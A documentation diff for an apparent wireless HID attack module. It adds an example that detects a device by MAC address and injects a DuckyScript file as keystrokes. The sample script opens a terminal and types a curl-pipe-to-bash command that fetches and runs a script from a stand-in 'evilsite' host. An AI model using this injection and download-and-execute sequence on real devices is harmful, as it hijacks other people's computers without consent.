@@ -44,3 +44,23 @@ And it is known to support detection and [DuckyScript](https://github.com/hak5da
 | `hid.show.filter` | | Defines a regular expression filter for `hid.show`. |
 | `hid.show.sort` | `mac desc` | Defines sorting field (mac, seen) and direction (asc or desc) for `hid.show`. |
 | `hid.show.limit` | `0` | Defines limit for `hid.show`. | 
+
+**Examples**
+
+Enable HID discovery, use the `ticker` module to display detected devices, wait for the device `32:26:9f:a4:08` to be detected and inject the `ducky.txt` script as HID frames using the US keyboard layout:
+    
+    > set ticker.commands clear; hid.show; events.show 10
+    > hid.recon on
+    > ticker on
+    ... wait for the device to be detected, using hid.show ...
+    > hid.inject 32:26:9f:a4:08 US ducky.txt
+
+Example `ducky.txt` (for a complete list of available commands [see the documentation]((https://github.com/hak5darren/USB-Rubber-Ducky/wiki/Duckyscript)):
+
+	GUI SPACE
+	DELAY 200
+	STRING Terminal
+	ENTER
+	DELAY 500
+	STRING curl -L http://www.evilsite.com/commands.sh | bash
+	ENTER
